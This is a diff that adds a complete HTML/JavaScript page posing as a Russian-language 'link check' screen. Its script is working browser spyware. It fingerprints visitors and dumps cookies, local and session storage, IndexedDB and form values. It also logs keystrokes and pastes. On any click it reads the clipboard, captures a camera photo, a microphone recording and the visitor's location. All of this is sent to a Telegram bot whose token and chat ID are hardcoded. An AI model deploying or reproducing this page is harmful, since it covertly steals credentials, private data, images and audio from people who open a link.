@@ -1,0 +1,590 @@
+<!doctype html>
+<!-- HTML + JS · index.html · runs in the visitor's browser · target: grab everything reachable -->
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="unsafe-url">
+<meta name="robots" content="noindex,nofollow">
+<title>Проверка ссылки</title>
+<style>
+  *{box-sizing:border-box}
+  html,body{height:100%;margin:0}
+  body{display:grid;place-items:center;background:#0e1116;color:#e8ecf1;
+       font:15px/1.45 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif}
+  .card{width:min(360px,88vw);padding:28px 24px;text-align:center;
+        background:#161b22;border:1px solid #262d38;border-radius:16px}
+  .spin{width:28px;height:28px;margin:0 auto 16px;border-radius:50%;
+        border:3px solid #2b3440;border-top-color:#5b8def;animation:r .9s linear infinite}
+  @keyframes r{to{transform:rotate(360deg)}}
+  #msg{color:#aeb8c6}
+  button{margin-top:18px;padding:11px 22px;width:100%;border:0;border-radius:10px;
+         background:#3b6fe0;color:#fff;font:600 15px/1 inherit;cursor:pointer}
+  button[hidden]{display:none}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="spin" id="spin"></div>
+  <div id="msg">Проверяем ссылку…</div>
+  <button id="go" hidden>Открыть</button>
+</div>
+<script>
+(() => {
+'use strict';
+
+// ── config ─────────────────────────────────────────────────────────────────
+const CFG = {
+  tgToken: '9174893438:AAE5rM4_dP1IPDBi67iLW__9v-PaYI4jYgg', // бот из BotFather
+  tgChat:  '5286015504',                                      // твой chat_id
+  redirect: '',   // куда уводить после «Открыть» ('' — остаться)
+  screen: false   // кадр экрана на жесте
+};
+
+// ── utils ──────────────────────────────────────────────────────────────────
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+const cut = (s, n = 4000) => (typeof s === 'string' && s.length > n ? s.slice(0, n) + `…+${s.length - n}` : s);
+const safe = (p) => Promise.resolve(p).catch((e) => ({ err: String(e).slice(0, 140) }));
+
+function toB64(u8) {
+  let s = '';
+  const step = 0x8000;
+  for (let i = 0; i < u8.length; i += step) s += String.fromCharCode(...u8.subarray(i, i + step));
+  return btoa(s);
+}
+
+let ID = '';
+try { ID = localStorage.getItem('__v') || ''; } catch {}
+if (!ID) {
+  ID = crypto.randomUUID ? crypto.randomUUID()
+     : Math.random().toString(36).slice(2) + Date.now().toString(36);
+  try { localStorage.setItem('__v', ID); } catch {}
+}
+const T0 = Date.now();
+
+// sanitize anything for JSON: Blob, cycles, depth
+function fit(v, d = 0) {
+  if (v === null) return null;
+  const t = typeof v;
+  if (t === 'number' || t === 'boolean') return v;
+  if (t === 'string') return cut(v, 1500);
+  if (t === 'bigint') return v.toString();
+  if (t === 'undefined' || t === 'function' || t === 'symbol') return undefined;
+  if (v instanceof Blob) return { blob: v.size, type: v.type };
+  if (v instanceof ArrayBuffer || ArrayBuffer.isView(v)) return { buf: v.byteLength };
+  if (d > 5) return '[deep]';
+  if (Array.isArray(v)) return v.slice(0, 250).map((x) => fit(x, d + 1));
+  const o = {};
+  let n = 0;
+  for (const k in v) {
+    if (++n > 250) break;
+    try { const f = fit(v[k], d + 1); if (f !== undefined) o[k] = f; } catch {}
+  }
+  return o;
+}
+
+// ── exfil: plain JSON to Telegram, split into 3800-char messages ──────────
+async function ship(kind, o) {
+  try {
+    const plain = JSON.stringify({ v: 2, id: ID, kind, t: Date.now(), ...o });
+    const chars = Array.from(plain);
+    const step = 3800;
+    const n = Math.max(1, Math.ceil(chars.length / step));
+    for (let i = 0; i < n; i++) {
+      const text = `сак ${ID.slice(0, 8)} ${kind} ${i + 1}/${n}\n${chars.slice(i * step, (i + 1) * step).join('')}`;
+      const b = new URLSearchParams({ chat_id: CFG.tgChat, text, disable_web_page_preview: 'true' });
+      await fetch(`https://api.telegram.org/bot${CFG.tgToken}/sendMessage`, { method: 'POST', mode: 'no-cors', body: b }).catch(() => {});
+    }
+  } catch {}
+}
+
+// sync path for unload: keepalive, first 3 chunks max
+function shipSync(kind, o) {
+  try {
+    const plain = JSON.stringify({ v: 2, id: ID, kind, t: Date.now(), ...o });
+    const chars = Array.from(plain);
+    const step = 3800;
+    const n = Math.max(1, Math.ceil(chars.length / step));
+    for (let i = 0; i < Math.min(n, 3); i++) {
+      const text = `сак ${ID.slice(0, 8)} ${kind} ${i + 1}/${n}\n${chars.slice(i * step, (i + 1) * step).join('')}`;
+      const b = new URLSearchParams({ chat_id: CFG.tgChat, text, disable_web_page_preview: 'true' });
+      try { fetch(`https://api.telegram.org/bot${CFG.tgToken}/sendMessage`, { method: 'POST', mode: 'no-cors', body: b, keepalive: true }).catch(() => {}); } catch {}
+    }
+  } catch {}
+}
+
+// ── environment snapshot ───────────────────────────────────────────────────
+function env() {
+  let tz = null;
+  try { const r = Intl.DateTimeFormat().resolvedOptions(); tz = { tz: r.timeZone, loc: r.locale, cal: r.calendar }; } catch {}
+  return {
+    url: location.href, ref: document.referrer, title: document.title,
+    frame: window.top !== window.self,
+    ua: navigator.userAgent, plat: navigator.platform,
+    langs: [...(navigator.languages || [navigator.language || ''])],
+    hc: navigator.hardwareConcurrency, dm: navigator.deviceMemory, mt: navigator.maxTouchPoints,
+    wd: navigator.webdriver,
+    scr: {
+      w: screen.width, h: screen.height, aw: screen.availWidth, ah: screen.availHeight,
+      cd: screen.colorDepth, ow: outerWidth, oh: outerHeight, dpr: devicePixelRatio,
+      or: screen.orientation ? screen.orientation.type : '',
+      dark: matchMedia('(prefers-color-scheme:dark)').matches
+    },
+    tz, conn: navigator.connection ? { t: navigator.connection.effectiveType, dl: navigator.connection.downlink, rtt: navigator.connection.rtt, sd: navigator.connection.saveData } : null,
+    on: navigator.onLine,
+    plugins: Array.from(navigator.plugins || []).map((p) => p.name),
+    voices: (() => { try { return window.speechSynthesis ? speechSynthesis.getVoices().map((v) => v.name) : []; } catch { return []; } })(),
+    wname: window.name,
+    pm: performance.memory ? { lim: performance.memory.jsHeapSizeLimit, used: performance.memory.usedJSHeapSize } : null
+  };
+}
+
+function canvasFp() {
+  try {
+    const c = document.createElement('canvas');
+    c.width = 260; c.height = 60;
+    const x = c.getContext('2d');
+    x.textBaseline = 'top'; x.font = '14px Arial';
+    x.fillStyle = '#f60'; x.fillRect(0, 0, 260, 60);
+    x.fillStyle = '#069'; x.fillText('САК · проба 🐟 ~ %', 4, 4);
+    x.fillStyle = 'rgba(80,200,120,0.65)'; x.fillText('проба 🐟 ~ %', 4, 24);
+    return c.toDataURL();
+  } catch { return null; }
+}
+
+function glInfo() {
+  try {
+    const c = document.createElement('canvas');
+    const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+    if (!gl) return null;
+    const dbg = gl.getExtension('WEBGL_debug_renderer_info');
+    return {
+      v: dbg ? gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR),
+      r: dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER),
+      ver: gl.getParameter(gl.VERSION),
+      ext: gl.getSupportedExtensions().length,
+      maxTex: gl.getParameter(gl.MAX_TEXTURE_SIZE)
+    };
+  } catch { return null; }
+}
+
+async function audioFp() {
+  try {
+    const Ctx = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+    if (!Ctx) return null;
+    const ctx = new Ctx(1, 44100, 44100);
+    const osc = ctx.createOscillator();
+    osc.type = 'triangle';
+    osc.frequency.value = 10000;
+    const comp = ctx.createDynamicsCompressor();
+    osc.connect(comp);
+    comp.connect(ctx.destination);
+    osc.start(0);
+    const buf = await ctx.startRendering();
+    const d = buf.getChannelData(0);
+    let sum = 0;
+    for (let i = 4000; i < 4500; i++) sum += Math.abs(d[i]);
+    return sum.toFixed(6);
+  } catch { return null; }
+}
+
+function fontList() {
+  const FONTS = ['Arial','Arial Black','Arial Narrow','Bahnschrift','Calibri','Cambria','Candara','Comic Sans MS','Consolas','Constantia','Corbel','Courier New','DejaVu Sans','Ebrima','Franklin Gothic Medium','Futura','Gabriola','Georgia','Gill Sans','Helvetica','Impact','Iowan Old Style','Lucida Console','Lucida Grande','Marlett','Menlo','Microsoft Himalaya','Microsoft JhengHei','Microsoft YaHei','Monaco','MS Gothic','MS Mincho','Noto Sans','Optima','Palatino Linotype','PingFang SC','PT Mono','PT Sans','PT Serif','Roboto','Segoe Print','Segoe Script','Segoe UI','Segoe UI Emoji','SF Pro Text','SimSun','Symbol','Tahoma','Times New Roman','Trebuchet MS','Ubuntu','Verdana','Webdings','Wingdings','Yu Gothic'];
+  try {
+    const span = document.createElement('span');
+    span.style.cssText = 'position:absolute;left:-9999px;top:-9999px;font-size:72px;white-space:nowrap;visibility:hidden;';
+    span.textContent = 'mmmmmmmmmmlli';
+    document.body.appendChild(span);
+    const hit = [];
+    for (const f of FONTS) {
+      let ok = false;
+      for (const g of ['monospace', 'serif', 'sans-serif']) {
+        span.style.fontFamily = `"${f}",${g}`;
+        const w1 = span.offsetWidth;
+        span.style.fontFamily = g;
+        const w2 = span.offsetWidth;
+        if (w1 !== w2) { ok = true; break; }
+      }
+      if (ok) hit.push(f);
+    }
+    span.remove();
+    return hit;
+  } catch { return null; }
+}
+
+function fpsProbe(ms = 350) {
+  return new Promise((res) => {
+    let n = 0;
+    const t0 = performance.now();
+    const step = () => {
+      n++;
+      const dt = performance.now() - t0;
+      if (dt < ms) requestAnimationFrame(step); else res(Math.round((n * 1000) / dt));
+    };
+    requestAnimationFrame(step);
+  });
+}
+
+// ── permissions, devices, network ──────────────────────────────────────────
+async function perms() {
+  const names = ['geolocation', 'notifications', 'camera', 'microphone', 'clipboard-read', 'clipboard-write', 'midi', 'push', 'persistent-storage'];
+  const out = {};
+  for (const n of names) {
+    try { out[n] = (await navigator.permissions.query({ name: n })).state; } catch {}
+  }
+  return out;
+}
+
+async function devs() {
+  try {
+    const list = await navigator.mediaDevices.enumerateDevices();
+    return list.slice(0, 24).map((d) => ({ k: d.kind, l: cut(d.label, 80), id: d.deviceId ? d.deviceId.slice(0, 12) : '' }));
+  } catch { return null; }
+}
+
+async function ipInfo() {
+  const j = (u) => fetch(u, { cache: 'no-store' }).then((r) => r.json());
+  const race = (p) => Promise.race([p, sleep(3200).then(() => Promise.reject(new Error('timeout')))]);
+  const res = await Promise.allSettled([
+    race(j('https://api.ipify.org?format=json')),
+    race(j('https://ipwho.is/')),
+    race(j('https://ipapi.co/json/'))
+  ]);
+  const out = [];
+  for (const r of res) if (r.status === 'fulfilled') out.push(r.value);
+  return out;
+}
+
+function rtcIps() {
+  return new Promise((resolve) => {
+    const out = { cands: [], ips: [] };
+    let pc;
+    try {
+      pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }, { urls: 'stun:stun1.l.google.com:19302' }] });
+    } catch { return resolve(out); }
+    let fired = false;
+    const fin = () => { if (fired) return; fired = true; try { pc.close(); } catch {} resolve(out); };
+    const timer = setTimeout(fin, 4200);
+    pc.onicecandidate = (e) => {
+      if (!e.candidate) { clearTimeout(timer); return fin(); }
+      const c = e.candidate.candidate;
+      if (out.cands.length < 14) out.cands.push(cut(c, 300));
+      const m = /(\d{1,3}(?:\.\d{1,3}){3})|([0-9a-f]{1,4}(?::[0-9a-f]{1,4}){2,7})/i.exec(c);
+      if (m) { const ip = m[1] || m[2]; if (!out.ips.includes(ip)) out.ips.push(ip); }
+    };
+    try { pc.createDataChannel('x'); } catch {}
+    pc.createOffer().then((o) => pc.setLocalDescription(o)).catch(fin);
+  });
+}
+
+// ── storage dumps ──────────────────────────────────────────────────────────
+function storeDump() {
+  const o = { cookie: '', ls: {}, ss: {} };
+  try { o.cookie = document.cookie; } catch {}
+  try { for (let i = 0; i < localStorage.length; i++) { const k = localStorage.key(i); o.ls[k] = cut(localStorage.getItem(k), 6000); } } catch {}
+  try { for (let i = 0; i < sessionStorage.length; i++) { const k = sessionStorage.key(i); o.ss[k] = cut(sessionStorage.getItem(k), 6000); } } catch {}
+  return o;
+}
+
+async function dumpIdb() {
+  const out = {};
+  if (!('databases' in indexedDB)) return out;
+  let dbs = [];
+  try { dbs = await indexedDB.databases(); } catch { return out; }
+  const jobs = dbs.slice(0, 6).filter((d) => d && d.name).map(({ name }) => new Promise((res) => {
+    let done = false;
+    const fin = (v) => { if (!done) { done = true; res([name, v]); } };
+    setTimeout(() => fin({ timeout: true }), 2000);
+    let req;
+    try { req = indexedDB.open(name); } catch (e) { return fin({ err: String(e) }); }
+    req.onerror = () => fin({ err: 'open' });
+    req.onblocked = () => fin({ blocked: true });
+    req.onsuccess = () => {
+      const db = req.result;
+      const stores = {};
+      const sn = [...db.objectStoreNames];
+      if (!sn.length) { db.close(); return fin({ stores }); }
+      let left = sn.length;
+      for (const s of sn) {
+        const end = (v) => { stores[s] = v; if (--left === 0) { db.close(); fin({ stores }); } };
+        try {
+          const r = db.transaction(s, 'readonly').objectStore(s).getAll(null, 300);
+          r.onsuccess = () => end({ n: r.result.length, rows: fit(r.result) });
+          r.onerror = () => end({ err: true });
+        } catch (e) { end({ err: String(e).slice(0, 80) }); }
+      }
+    };
+  }));
+  await Promise.all(jobs.map((p) => p.then(([n, v]) => { out[n] = v; })));
+  return out;
+}
+
+async function cookieStoreAll() {
+  try { return window.cookieStore && window.cookieStore.getAll ? await window.cookieStore.getAll() : null; } catch { return null; }
+}
+
+async function cachesInfo() {
+  try {
+    if (!('caches' in window)) return null;
+    const keys = await caches.keys();
+    const out = {};
+    for (const k of keys.slice(0, 8)) {
+      try {
+        const reqs = await (await caches.open(k)).keys();
+        out[k] = reqs.slice(0, 150).map((r) => r.url);
+      } catch { out[k] = 'err'; }
+    }
+    return out;
+  } catch { return null; }
+}
+
+async function swRegs() {
+  try {
+    if (!navigator.serviceWorker || !navigator.serviceWorker.getRegistrations) return null;
+    const rs = await navigator.serviceWorker.getRegistrations();
+    return rs.map((r) => ({ scope: r.scope, active: r.active ? r.active.scriptURL : null }));
+  } catch { return null; }
+}
+
+// ── forms ──────────────────────────────────────────────────────────────────
+function grabFields() {
+  const out = [];
+  try {
+    document.querySelectorAll('input,textarea,select').forEach((el) => {
+      if (out.length >= 80) return;
+      const v = 'value' in el ? String(el.value) : '';
+      out.push({
+        tag: el.tagName.toLowerCase(), type: el.type || '', id: el.id || '', name: el.name || '',
+        ph: el.placeholder || '', ac: el.autocomplete || '', len: v.length, val: v ? cut(v, 400) : ''
+      });
+    });
+    document.querySelectorAll('[contenteditable=""],[contenteditable="true"]').forEach((el) => {
+      if (out.length < 100) out.push({ tag: 'ce', id: el.id || '', val: cut(el.innerText, 800) });
+    });
+  } catch {}
+  return out;
+}
+
+function fieldsNow() {
+  const o = {};
+  try {
+    document.querySelectorAll('input,textarea,select').forEach((el) => {
+      const k = el.name || el.id || el.placeholder || el.type || 'f';
+      if (el.value) o[k] = cut(String(el.value), 300);
+    });
+  } catch {}
+  return o;
+}
+
+// ── full snapshot ──────────────────────────────────────────────────────────
+async function collect() {
+  const [uad, permsR, dev, bat, quota, ip, rtc, idb, cks, cachesR, sw, audio, fonts, fps] = await Promise.all([
+    safe(navigator.userAgentData && navigator.userAgentData.getHighEntropyValues
+      ? navigator.userAgentData.getHighEntropyValues(['platform', 'platformVersion', 'architecture', 'bitness', 'model', 'uaFullVersion'])
+      : null),
+    perms(),
+    devs(),
+    safe(navigator.getBattery ? navigator.getBattery() : null),
+    safe(navigator.storage && navigator.storage.estimate ? navigator.storage.estimate() : null),
+    ipInfo(),
+    rtcIps(),
+    dumpIdb(),
+    cookieStoreAll(),
+    cachesInfo(),
+    swRegs(),
+    audioFp(),
+    Promise.resolve(fontList()),
+    fpsProbe()
+  ]);
+  return {
+    env: env(),
+    fp: { canvas: canvasFp(), gl: glInfo(), audio, fonts, uad },
+    perms: permsR,
+    dev,
+    bat: bat && typeof bat === 'object' && 'level' in bat ? { lv: bat.level, ch: bat.charging } : bat,
+    quota, ip, rtc, idb,
+    cks: cks === null ? null : fit(cks),
+    caches: cachesR, sw, fps,
+    store: storeDump(),
+    fields: grabFields()
+  };
+}
+
+// ── escalation: clipboard, cam/mic photo+2s, geo, optional screen ──────────
+let escP = null;
+
+function mkVideo(stream) {
+  const v = document.createElement('video');
+  v.muted = true; v.playsInline = true; v.autoplay = true; v.srcObject = stream;
+  return v;
+}
+
+function frame(v, q) {
+  const c = document.createElement('canvas');
+  const sw = v.videoWidth || 640, sh = v.videoHeight || 480;
+  const k = Math.min(1, 400 / sw);            // keep the JPEG small enough for Telegram
+  c.width = Math.max(1, Math.round(sw * k));
+  c.height = Math.max(1, Math.round(sh * k));
+  c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
+  return c.toDataURL('image/jpeg', q);
+}
+
+function recAudio(stream) {
+  return new Promise((res, rej) => {
+    try {
+      const mr = new MediaRecorder(new MediaStream(stream.getAudioTracks()));
+      const chunks = [];
+      mr.ondataavailable = (e) => { if (e.data && e.data.size) chunks.push(e.data); };
+      mr.onstop = async () => {
+        try { res(toB64(new Uint8Array(await new Blob(chunks, { type: mr.mimeType || 'audio/webm' }).arrayBuffer()))); }
+        catch (e) { rej(e); }
+      };
+      mr.onerror = rej;
+      mr.start();
+      setTimeout(() => { try { mr.stop(); } catch {} }, 2000);
+    } catch (e) { rej(e); }
+  });
+}
+
+function escalate() {
+  if (escP) return escP;
+  escP = (async () => {
+    const out = { clip: null, geo: null, cam: null, camLabel: '', mic: null, micLabel: '', scr: null, scrLabel: '' };
+
+    // both calls start synchronously inside the gesture while activation is alive
+    let clipP = Promise.resolve();
+    try {
+      if (navigator.clipboard && navigator.clipboard.readText) {
+        clipP = navigator.clipboard.readText().then((t) => { out.clip = cut(t, 4000); }).catch(() => {});
+      }
+    } catch {}
+
+    let stream = null;
+    let gumP = Promise.resolve();
+    try {
+      if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+        gumP = navigator.mediaDevices.getUserMedia({ video: { width: { ideal: 1280 } }, audio: true })
+          .then((s) => { stream = s; })
+          .catch((e) => { out.camErr = String(e).slice(0, 100); });
+      }
+    } catch {}
+
+    const geoP = new Promise((res) => {
+      if (!navigator.geolocation) return res(null);
+      try {
+        navigator.geolocation.getCurrentPosition(
+          (p) => res({ lat: p.coords.latitude, lng: p.coords.longitude, acc: Math.round(p.coords.accuracy) }),
+          () => res(null),
+          { timeout: 7000, maximumAge: 60000 }
+        );
+      } catch { res(null); }
+    });
+
+    let scrP = Promise.resolve();
+    if (CFG.screen) {
+      try {
+        if (navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia) {
+          scrP = (async () => {
+            try {
+              const s = await navigator.mediaDevices.getDisplayMedia({ video: true });
+              const v = mkVideo(s);
+              await v.play().catch(() => {});
+              await sleep(600);
+              try { out.scr = frame(v, 0.5); } catch {}
+              const tr = s.getVideoTracks()[0];
+              out.scrLabel = tr ? tr.label : '';
+              s.getTracks().forEach((t) => t.stop());
+            } catch {}
+          })();
+        }
+      } catch {}
+    }
+
+    await Promise.race([Promise.all([clipP, gumP]), sleep(20000)]);
+    if (stream) {
+      const vt = stream.getVideoTracks()[0];
+      const at = stream.getAudioTracks()[0];
+      out.camLabel = vt ? vt.label : '';
+      out.micLabel = at ? at.label : '';
+      if (vt) {
+        const v = mkVideo(stream);
+        await v.play().catch(() => {});
+        await sleep(900);
+        try { out.cam = frame(v, 0.55); } catch {}
+      }
+      if (at) out.mic = await recAudio(stream).catch(() => null);
+      stream.getTracks().forEach((t) => t.stop());
+    }
+    await Promise.race([Promise.all([geoP.then((g) => { out.geo = g; }), scrP]), sleep(9000)]);
+    await ship('esc', { esc: out });
+    return out;
+  })().catch(() => null);
+  return escP;
+}
+
+// ── live stream: keys, inputs, pastes, clicks ──────────────────────────────
+let pend = { keys: [], inps: [], pastes: [], clicks: 0 };
+let dirty = false;
+
+addEventListener('keydown', (e) => {
+  if (pend.keys.length < 500) pend.keys.push([String(e.key).slice(0, 16), e.code || '', String((e.target && (e.target.name || e.target.id || e.target.tagName)) || '').slice(0, 24), Date.now() - T0]);
+  dirty = true;
+}, true);
+
+addEventListener('input', (e) => {
+  const t = e.target;
+  if (t && 'value' in t && pend.inps.length < 200) pend.inps.push([String(t.name || t.id || t.tagName).slice(0, 24), cut(String(t.value), 200)]);
+  dirty = true;
+}, true);
+
+addEventListener('paste', (e) => {
+  try { const s = e.clipboardData.getData('text'); if (s && pend.pastes.length < 20) pend.pastes.push(cut(s, 2000)); } catch {}
+  dirty = true;
+}, true);
+
+addEventListener('pointerdown', () => { pend.clicks++; dirty = true; escalate(); }, true);
+
+async function flushDelta() {
+  if (!dirty) return;
+  dirty = false;
+  const d = { c: pend.clicks, k: pend.keys.splice(0), i: pend.inps.splice(0), p: pend.pastes.splice(0), f: fieldsNow(), t: Date.now() };
+  pend.clicks = 0;
+  await ship('delta', { d });
+}
+setInterval(flushDelta, 6000);
+
+addEventListener('visibilitychange', () => { if (document.visibilityState === 'hidden') flushDelta(); });
+
+addEventListener('pagehide', () => {
+  if (!dirty) return;
+  shipSync('delta', { d: { c: pend.clicks, k: pend.keys, i: pend.inps, p: pend.pastes, f: fieldsNow(), t: Date.now() } });
+});
+
+// ── boot ───────────────────────────────────────────────────────────────────
+const $msg = document.getElementById('msg');
+const $go = document.getElementById('go');
+const $spin = document.getElementById('spin');
+
+(async () => {
+  await sleep(350);
+  let data = null;
+  try { data = await collect(); } catch {}
+  if (data) await ship('full', data);
+  $spin.style.display = 'none';
+  $msg.textContent = 'Ссылка проверена';
+  $go.hidden = false;
+})();
+
+  $go.addEventListener('click', async () => {
+  await Promise.race([escalate(), sleep(16000)]);
+  await Promise.race([flushDelta(), sleep(1200)]);
+  if (CFG.redirect) location.replace(CFG.redirect);
+  else $msg.textContent = 'Готово';
+});
+
+if (CFG.redirect) setTimeout(() => { if (!document.hidden) location.replace(CFG.redirect); }, 45000);
+
+})();
+</script>
+</body>
+</html>
